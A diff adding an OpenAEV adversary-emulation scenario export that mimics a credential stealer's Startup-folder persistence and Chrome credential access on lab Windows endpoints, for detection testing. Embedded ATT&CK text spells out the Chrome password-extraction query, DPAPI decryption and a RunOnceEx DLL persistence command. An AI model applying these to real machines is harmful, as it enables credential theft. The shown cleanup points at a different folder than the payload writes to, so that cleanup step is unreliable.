@@ -1,0 +1,1779 @@
+{
+  "export_version": 1,
+  "scenario_articles": [],
+  "scenario_challenges": [],
+  "scenario_channels": [],
+  "scenario_documents": [],
+  "scenario_information": {
+    "scenario_category": "data-exfiltration",
+    "scenario_default_kill_chain": null,
+    "scenario_dependencies": null,
+    "scenario_description": "Emulates, on a lab Windows endpoint, the on-host behaviour of the credential stealer distributed through a trusted engine-diagnostic updater in a software supply-chain campaign observed in early December 2026 (campaign reported by Microsoft and Field Effect; unattributed operator likely using an agentic offensive framework). The emulation is inert and reversible: no real malware, no command-and-control, no real credential theft. Every step stages only benign lab sentinel markers under C:\\ProgramData and removes them on cleanup.\n\nKill chain emulated: all-users Startup persistence (T1547.001); browser-credential access (T1555.003); Windows Credential Manager enumeration and host discovery (T1555.004, T1082, T1016); inert local credential-file and private-key collection and staging (T1552.001, T1552.004, T1005); and an inert exfiltration attempt over HTTPS (T1048.002). The collection and exfiltration steps never read or send a real secret: they create and send only non-secret lab sentinel files, and the only network destination is the user's own authorized host.\n\nSide effects: each step creates files under C:\\ProgramData (and the persistence step a benign item in the all-users Startup folder); every step ships a cleanup command that removes what it created. One step attempts an outbound HTTPS POST of an inert sentinel archive to an authorized destination.\n\nTarget: the endpoint steps run through the OpenAEV agent on the target asset group. Before running the scenario, point the injects at the asset group of Windows endpoints that run an OpenAEV agent in your environment.",
+    "scenario_documents": [],
+    "scenario_id": "a712ab03-53d0-57db-915e-d6bb9524c8df",
+    "scenario_lessons_anonymized": false,
+    "scenario_lessons_enabled": false,
+    "scenario_mail_from": "simulation@example.org",
+    "scenario_main_focus": "endpoint-protection",
+    "scenario_message_footer": null,
+    "scenario_message_header": null,
+    "scenario_name": "SerDia Updater Supply-Chain Credential Stealer - Persistence, Browser Credential Access and Collection",
+    "scenario_severity": "high",
+    "scenario_subtitle": "",
+    "scenario_tags": [
+      "bf308058-ad76-56cf-b2d6-d93d2ac6131b",
+      "0f152c52-4007-525b-9c39-6b95aea102de",
+      "6d641383-89d3-57f1-8407-a8b8efc2de6b"
+    ]
+  },
+  "scenario_injects": [
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "expectations": [
+          {
+            "expectation_name": "Browser credential access is detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_name": "Browser credential access is prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 60,
+      "inject_depends_on": [],
+      "inject_description": "Emulates the stealer locating where Chromium-based browsers keep stored credentials. It checks the Chrome Login Data path read-only and records its presence; it opens no database, reads no secret and decrypts nothing. Writes one benign marker and cleans it up.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "5a2f5ddc-f52d-540b-8d51-e04ced15bfee",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "e9c1b76d-9b58-555e-898b-d1c2de0d31af",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Browser credential path check - read-only locate",
+            "fr": "Browser credential path check - read-only locate"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": "Adversaries may acquire credentials from web browsers by reading files specific to the target browser.(Citation: Talos Olympic Destroyer 2018) Web browsers commonly save credentials such as website usernames and passwords so that they do not need to be entered manually in the future. Web browsers typically store the credentials in an encrypted format within a credential store; however, methods exist to extract plaintext credentials from web browsers.\n\nFor example, on Windows systems, encrypted credentials may be obtained from Google Chrome by reading a database file, <code>AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data</code> and executing a SQL query: <code>SELECT action_url, username_value, password_value FROM logins;</code>. The plaintext password can then be obtained by passing the encrypted credentials to the Windows API function <code>CryptUnprotectData</code>, which uses the victim’s cached logon credentials as the decryption key.(Citation: Microsoft CryptUnprotectData April 2018)\n \nAdversaries have executed similar procedures for common web browsers such as FireFox, Safari, Edge, etc.(Citation: Proofpoint Vega Credential Stealer May 2018)(Citation: FireEye HawkEye Malware July 2017) Windows stores Internet Explorer and Microsoft Edge credentials in Credential Lockers managed by the [Windows Credential Manager](https://attack.mitre.org/techniques/T1555/004).\n\nAdversaries may also acquire credentials by searching web browser process memory for patterns that commonly match credentials.(Citation: GitHub Mimikittenz July 2016)\n\nAfter acquiring credentials from web browsers, adversaries may attempt to recycle the credentials across different systems and/or accounts in order to expand access. This can result in significantly furthering an adversary's objective in cases where credentials gained from web browsers overlap with privileged accounts (e.g. domain administrator).",
+            "attack_pattern_external_id": "T1555.003",
+            "attack_pattern_id": "efc6b4cd-c39c-5ddc-a5e5-4a4c4b5d3a68",
+            "attack_pattern_kill_chain_phases": [
+              {
+                "phase_description": "The adversary is trying to steal account names and passwords.\n\nCredential Access consists of techniques for stealing credentials like account names and passwords. Techniques used to get credentials include keylogging or credential dumping. Using legitimate credentials can give adversaries access to systems, make them harder to detect, and provide the opportunity to create more accounts to help achieve their goals.",
+                "phase_external_id": "TA0006",
+                "phase_id": "c8a3abd0-16a8-5209-b240-5b23983d5dd7",
+                "phase_kill_chain_name": "mitre-attack",
+                "phase_name": "Credential Access",
+                "phase_order": 7,
+                "phase_shortname": "credential-access",
+                "phase_stix_id": "x-mitre-tactic--2558fd61-8c75-4730-94c4-11926db2a263"
+              }
+            ],
+            "attack_pattern_name": "Credentials from Web Browsers"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"e9c1b76d-9b58-555e-898b-d1c2de0d31af\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Browser credential path check - read-only locate\",\"fr\":\"Browser credential path check - read-only locate\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "e9c1b76d-9b58-555e-898b-d1c2de0d31af",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Browser credential path check - read-only locate",
+          "fr": "Browser credential path check - read-only locate"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "$ErrorActionPreference='SilentlyContinue'\n$marker='LAB-SENTINEL-NOT-A-REAL-SECRET'\n$labDir='C:\\ProgramData\\serdia-lab-browser'\nNew-Item -ItemType Directory -Force -Path $labDir | Out-Null\n$receipt=Join-Path $labDir 'browser-cred-touch.lab.txt'\n$loginDb=Join-Path $env:LOCALAPPDATA 'Google\\Chrome\\User Data\\Default\\Login Data'\n$status='ABSENT'\nif(Test-Path -LiteralPath $loginDb){ $fi=Get-Item -LiteralPath $loginDb -Force -ErrorAction SilentlyContinue; if($fi){ $status='PRESENT_size='+$fi.Length } else { $status='PRESENT_LOCKED' } }\nSet-Content -LiteralPath $receipt -Value ($marker+' browser-cred location='+$loginDb+' status='+$status) -Encoding ascii\nWrite-Output ('SERDIA_LAB browser-cred: '+$status)\nexit 0",
+          "command_executor": "psh",
+          "payload_arguments": [],
+          "payload_cleanup_command": "$ErrorActionPreference='SilentlyContinue'\n$labDir='C:\\ProgramData\\serdia-lab'\n$receipt=Join-Path $labDir 'browser-cred-touch.lab.txt'\nif(Test-Path -LiteralPath $receipt){ Remove-Item -LiteralPath $receipt -Force -ErrorAction SilentlyContinue }\nexit 0",
+          "payload_cleanup_executor": "psh",
+          "payload_description": "Safe-by-design inert emulation of T1555.003 Credentials from Web Browsers for authorized lab Windows endpoint-behaviour testing. Locates the Chrome 'Login Data' SQLite path read-only (Test-Path and file metadata only), never opens the database, never reads a secret, never decrypts DPAPI, downloads no binary. Writes one benign marker receipt under C:\\ProgramData\\serdia-lab and prints a greppable status line; cleanup removes the receipt.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {},
+          "payload_external_id": "3941f5f9-318b-5341-9f7a-b4deeac2b412",
+          "payload_id": "547002f4-d094-5445-96b4-a60aa78d96ff",
+          "payload_name": "Browser credential path check - read-only locate",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "2. Access stored browser credentials (T1555.003)"
+    },
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "batstartup_bat_atomicredteam_path": "./ExternalPayloads/T1547.001/src/batstartup.bat",
+        "expectations": [
+          {
+            "expectation_name": "Startup-folder persistence is detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_name": "Startup-folder persistence is prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 0,
+      "inject_depends_on": [],
+      "inject_description": "Emulates the updater stealer dropping a launcher into the all-users Startup folder so its components run at logon. Writes a benign batch file to the Startup folder; the cleanup removes it. No payload download, no network callback.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "5b702539-2345-535b-b0df-d71c2ad7ccc9",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "bbf0921b-e9bc-5b52-8484-0d5b960281be",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "SIEM",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": "text",
+              "defaultValue": "./ExternalPayloads/T1547.001/src/batstartup.bat",
+              "key": "batstartup_bat_atomicredteam_path",
+              "label": "batstartup_bat_atomicredteam_path",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": true,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "text",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Suspicious bat file run from startup Folder",
+            "fr": "Suspicious bat file run from startup Folder"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": "Adversaries may achieve persistence by adding a program to a startup folder or referencing it with a Registry run key. Adding an entry to the \"run keys\" in the Registry or startup folder will cause the program referenced to be executed when a user logs in.(Citation: Microsoft Run Key) These programs will be executed under the context of the user and will have the account's associated permissions level.\n\nThe following run keys are created by default on Windows systems:\n\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce</code>\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Run</code>\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce</code>\n\nRun keys may exist under multiple hives.(Citation: Microsoft Wow6432Node 2018)(Citation: Malwarebytes Wow6432Node 2016) The <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnceEx</code> is also available but is not created by default on Windows Vista and newer. Registry run key entries can reference programs directly or list them as a dependency.(Citation: Microsoft Run Key) For example, it is possible to load a DLL at logon using a \"Depend\" key with RunOnceEx: <code>reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnceEx\\0001\\Depend /v 1 /d \"C:\\temp\\evil[.]dll\"</code> (Citation: Oddvar Moe RunOnceEx Mar 2018)\n\nPlacing a program within a startup folder will also cause that program to execute when a user logs in. There is a startup folder location for individual user accounts as well as a system-wide startup folder that will be checked regardless of which user account logs in. The startup folder path for the current user is <code>C:\\Users\\\\[Username]\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup</code>. The startup folder path for all users is <code>C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp</code>.\n\nThe following Registry keys can be used to set startup folder items for persistence:\n\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\User Shell Folders</code>\n* 